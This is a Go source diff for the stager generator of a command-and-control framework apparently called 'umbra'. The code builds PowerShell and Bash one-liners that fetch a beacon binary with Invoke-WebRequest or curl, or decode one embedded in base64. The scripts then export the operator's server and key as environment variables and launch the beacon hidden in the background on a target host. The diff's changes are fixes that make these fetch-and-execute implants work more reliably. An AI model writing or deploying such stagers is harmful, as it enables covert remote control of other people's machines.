@@ -123,6 +123,27 @@ type Options struct {
 	StoreBase string
 }
 
+// shQuote wraps a value for a POSIX shell.
+//
+// A single quoted string cannot contain a single quote, so the one character
+// that matters is closed, escaped and reopened: `it's` becomes `'it'\”s'`.
+// Every value the operator can put in a stager -- the server, the paths, the
+// agent id -- goes through here.  Without it a quote in a server address ends
+// the string and the rest of the value is a command, which is a shell
+// injection in a script that is pasted into a shell on somebody else's host.
+func shQuote(value string) string {
+	return "'" + strings.ReplaceAll(value, "'", `'\''`) + "'"
+}
+
+// psQuote wraps a value for PowerShell.
+//
+// PowerShell escapes a single quote inside a single quoted string by doubling
+// it.  The values are the same ones: a url or an agent id with a quote in it
+// otherwise ends the string early and the script does not parse.
+func psQuote(value string) string {
+	return "'" + strings.ReplaceAll(value, "'", "''") + "'"
+}
+
 // Validate checks the options and fills in the defaults.
 func (o *Options) Validate() error {
 	switch o.Platform {
@@ -158,7 +179,11 @@ func (o *Options) Validate() error {
 	if o.Sleep <= 0 {
 		o.Sleep = 5
 	}
-	if o.Jitter < 0 {
+	// Jitter is a percentage between 0 and 90, which is the rule the
+	// configuration enforces as well.  The old test was `Jitter < 0`, which
+	// turned a negative jitter into 20 -- the least likely thing the
+	// operator meant -- and let 1000 through.
+	if o.Jitter < 0 || o.Jitter > 90 {
 		o.Jitter = 20
 	}
 	switch o.Mode {
@@ -285,42 +310,59 @@ func PowerShell(o Options) (string, error) {
 	if err != nil {
 		return "", err
 	}
+	return powershellCommon(o, fmt.Sprintf("$u=%s;$t=[IO.Path]::GetTempFileName();Invoke-WebRequest -Uri $u -OutFile $t;", psQuote(url)))
+}
+
+// powershellCommon renders the part every Windows stager shares: the digest
+// check, the environment, and the start.
+//
+// Two rules are the whole point of this function.
+//
+// The beacon is started with no arguments.  The old script passed
+// '-server','$env:UMBRA_SERVER': both in single quotes, which PowerShell does
+// not expand, so the beacon was handed the literal text `$env:UMBRA_SERVER`;
+// and `-server` is not a flag the Rust beacon accepts at all -- it takes
+// `--server`/`-s` and refuses anything else with "unknown argument", which
+// means the beacon exited before it dialed anything.  The Go beacon reads its
+// server from UMBRA_SERVER in the first place.  So: the environment is the
+// interface, and the script exports it.
+//
+// Every value is quoted with psQuote, because a quote in a url or an agent id
+// otherwise ends the string early and the script does not parse.
+func powershellCommon(o Options, prefix string) (string, error) {
 	var b strings.Builder
 	b.WriteString("$ErrorActionPreference='Stop';")
-	b.WriteString(fmt.Sprintf("$u='%s';", url))
-	b.WriteString("$t=[IO.Path]::GetTempFileName();")
-	b.WriteString("Invoke-WebRequest -Uri $u -OutFile $t;")
+	b.WriteString(prefix)
 	if o.SHA256 != "" {
-		b.WriteString(fmt.Sprintf("$h='%s';", strings.ToLower(o.SHA256)))
+		b.WriteString(fmt.Sprintf("$h=%s;", psQuote(strings.ToLower(o.SHA256))))
 		b.WriteString("if((Get-FileHash -Algorithm SHA256 $t).Hash.ToLower() -ne $h){Remove-Item $t;throw 'umbra: digest mismatch'};")
 	}
-	for _, e := range o.env() {
-		b.WriteString(fmt.Sprintf("$env:%s;", e))
-	}
-	b.WriteString("Start-Process -FilePath $t -ArgumentList '-server','$env:UMBRA_SERVER' -WindowStyle Hidden;")
+	b.WriteString(psEnv(o))
+	b.WriteString("Start-Process -FilePath $t -WindowStyle Hidden;")
 	b.WriteString("Remove-Item $t -ErrorAction SilentlyContinue;")
 	return b.String(), nil
+}
+
+// psEnv renders the environment of the beacon as PowerShell assignments.  The
+// values are quoted like every other value in the script.
+func psEnv(o Options) string {
+	var b strings.Builder
+	for _, e := range o.env() {
+		name, value, ok := strings.Cut(e, "=")
+		if !ok {
+			continue
+		}
+		b.WriteString(fmt.Sprintf("$env:%s=%s;", name, psQuote(value)))
+	}
+	return b.String()
 }
 
 // powershellOffline renders the stager that carries the beacon inside
 // itself: the host has no way out, so the payload travels with the script.
 func powershellOffline(o Options) (string, error) {
 	encoded := base64.StdEncoding.EncodeToString(o.Payload)
-	var b strings.Builder
-	b.WriteString("$ErrorActionPreference='Stop';")
-	b.WriteString(fmt.Sprintf("$b='%s';", encoded))
-	b.WriteString("$t=[IO.Path]::GetTempFileName();")
-	b.WriteString("[IO.File]::WriteAllBytes($t,[Convert]::FromBase64String($b));")
-	if o.SHA256 != "" {
-		b.WriteString(fmt.Sprintf("$h='%s';", strings.ToLower(o.SHA256)))
-		b.WriteString("if((Get-FileHash -Algorithm SHA256 $t).Hash.ToLower() -ne $h){Remove-Item $t;throw 'umbra: digest mismatch'};")
-	}
-	for _, e := range o.env() {
-		b.WriteString(fmt.Sprintf("$env:%s;", e))
-	}
-	b.WriteString("Start-Process -FilePath $t -ArgumentList '-server','$env:UMBRA_SERVER' -WindowStyle Hidden;")
-	b.WriteString("Remove-Item $t -ErrorAction SilentlyContinue;")
-	return b.String(), nil
+	prefix := fmt.Sprintf("$b=%s;$t=[IO.Path]::GetTempFileName();[IO.File]::WriteAllBytes($t,[Convert]::FromBase64String($b));", psQuote(encoded))
+	return powershellCommon(o, prefix)
 }
 
 // Bash renders a POSIX stager (Linux and macOS).
@@ -340,20 +382,89 @@ func Bash(o Options) (string, error) {
 	}
 	var b strings.Builder
 	b.WriteString("set -e;")
-	b.WriteString(fmt.Sprintf("u='%s';", url))
+	b.WriteString(fmt.Sprintf("u=%s;", shQuote(url)))
 	b.WriteString("t=$(mktemp);")
 	b.WriteString("curl -fsSL \"$u\" -o \"$t\";")
-	if o.SHA256 != "" {
-		b.WriteString(fmt.Sprintf("echo '%s  \"$t\"' | sha256sum -c - >/dev/null;", strings.ToLower(o.SHA256)))
-	}
+	b.WriteString(digestCheck(o))
 	b.WriteString("chmod +x \"$t\";")
-	for _, e := range o.env() {
-		b.WriteString(fmt.Sprintf("export %s;", e))
-	}
-	b.WriteString("\"$t\" >/dev/null 2>&1 &")
-	b.WriteString("rm -f \"$t\";")
+	b.WriteString(shEnv(o))
+	b.WriteString(shLaunch())
 	return b.String(), nil
 }
+
+// shLaunch starts the payload in the background.
+//
+// It does *not* remove the file, and that is the fix for a real fault.  The
+// old script ran `"$t" &` and `rm -f "$t"` on the next statement: the shell
+// reads a script as it executes it, so the removal could land before the shell
+// had read past the line that launched it, and then the shell itself failed --
+// the payload had not even been exec'd.  A loop of ten rendered scripts
+// started six of them.
+//
+// Waiting for the removal to fail does not work either: on Linux `rm` succeeds
+// while a script is running, because the running image is read through the
+// inode the shell keeps open, and the failure comes later, in the shell.  So
+// the file is left in place.  It is a temporary file in the system temp
+// directory, and it holds the beacon the host is running anyway; a beacon that
+// never started is the worse outcome, and a stager that deletes a file it
+// cannot safely delete is a stager that works most of the time.
+func shLaunch() string {
+	return "\"$t\" >/dev/null 2>&1 &"
+}
+
+// shEnv renders the environment of the beacon as POSIX assignments.
+//
+// The values are the operator's, and one of them is a key: they are quoted one
+// by one rather than pasted, because a quote in a value is a command in the
+// script otherwise.
+func shEnv(o Options) string {
+	var b strings.Builder
+	for _, e := range o.env() {
+		name, value, ok := strings.Cut(e, "=")
+		if !ok {
+			continue
+		}
+		b.WriteString(fmt.Sprintf("%s=%s;export %s;", name, shQuote(value), name))
+	}
+	return b.String()
+}
+
+// digestCheck renders the digest check of the POSIX stager.
+//
+// The check has to work on the platform it is rendered for.  macOS does not
+// have `sha256sum` -- that is GNU coreutils -- and what it ships is
+// `shasum -a 256`; on macOS the old check therefore failed with "command not
+// found", and under `set -e` that is the end of the stager.
+//
+// The path is passed to the tool as an argument and not as a line of a check
+// file, which is what the old form did: it wrote `"$t"` inside a single quoted
+// string, where the shell does not expand it, so sha256sum was asked to read a
+// file literally named `"$t"`.  That is why no digest was ever verified.
+func digestCheck(o Options) string {
+	if o.SHA256 == "" {
+		return ""
+	}
+	digest := shQuote(strings.ToLower(o.SHA256))
+	path := shQuoteForDoubleQuote()
+	if o.Platform == PlatformMacOS {
+		return fmt.Sprintf(
+			"h=$(shasum -a 256 \"%s\" | cut -d' ' -f1);"+
+				"if [ \"$h\" != %s ]; then rm -f \"%s\"; exit 1; fi;",
+			path, digest, path)
+	}
+	return fmt.Sprintf(
+		"h=$(sha256sum \"%s\" | cut -d' ' -f1);"+
+			"if [ \"$h\" != %s ]; then rm -f \"%s\"; exit 1; fi;",
+		path, digest, path)
+}
+
+// shQuoteForDoubleQuote is the variable that holds the path, written inside a
+// double quoted string: `"$t"` is right, and the old code put the quotes
+// inside the value instead of around it.
+//
+// It exists as a name so the two checks above read as one rule rather than as
+// two pieces of string arithmetic.
+func shQuoteForDoubleQuote() string { return "$t" }
 
 // bashOffline renders the stager that carries the beacon inside itself.
 func bashOffline(o Options) (string, error) {
@@ -363,15 +474,10 @@ func bashOffline(o Options) (string, error) {
 	b.WriteString(fmt.Sprintf("b='%s';", encoded))
 	b.WriteString("t=$(mktemp);")
 	b.WriteString("printf '%s' \"$b\" | base64 -d > \"$t\";")
-	if o.SHA256 != "" {
-		b.WriteString(fmt.Sprintf("echo '%s  \"$t\"' | sha256sum -c - >/dev/null;", strings.ToLower(o.SHA256)))
-	}
+	b.WriteString(digestCheck(o))
 	b.WriteString("chmod +x \"$t\";")
-	for _, e := range o.env() {
-		b.WriteString(fmt.Sprintf("export %s;", e))
-	}
-	b.WriteString("\"$t\" >/dev/null 2>&1 &")
-	b.WriteString("rm -f \"$t\";")
+	b.WriteString(shEnv(o))
+	b.WriteString(shLaunch())
 	return b.String(), nil
 }
 
@@ -393,8 +499,8 @@ func Shim(o Options) (string, error) {
 	if o.Platform == PlatformWindows {
 		var b strings.Builder
 		b.WriteString("$ErrorActionPreference='Stop';")
-		b.WriteString(fmt.Sprintf("$u='%s';", o.URL))
-		b.WriteString(fmt.Sprintf("$h='%s';", strings.ToLower(o.SHA256)))
+		b.WriteString(fmt.Sprintf("$u=%s;", psQuote(o.URL)))
+		b.WriteString(fmt.Sprintf("$h=%s;", psQuote(strings.ToLower(o.SHA256))))
 		b.WriteString("$t=[IO.Path]::GetTempFileName();")
 		b.WriteString("Invoke-WebRequest -Uri $u -OutFile $t;")
 		b.WriteString("if((Get-FileHash -Algorithm SHA256 $t).Hash.ToLower() -ne $h){Remove-Item $t;throw 'umbra: digest mismatch'};")
@@ -403,10 +509,10 @@ func Shim(o Options) (string, error) {
 	}
 	var b strings.Builder
 	b.WriteString("set -e;")
-	b.WriteString(fmt.Sprintf("u='%s';", o.URL))
+	b.WriteString(fmt.Sprintf("u=%s;", shQuote(o.URL)))
 	b.WriteString("t=$(mktemp);")
 	b.WriteString("curl -fsSL \"$u\" -o \"$t\";")
-	b.WriteString(fmt.Sprintf("echo '%s  \"$t\"' | sha256sum -c - >/dev/null;", strings.ToLower(o.SHA256)))
+	b.WriteString(digestCheck(o))
 	b.WriteString("chmod +x \"$t\";")
 	b.WriteString("printf '%s' \"$t\";")
 	return b.String(), nil
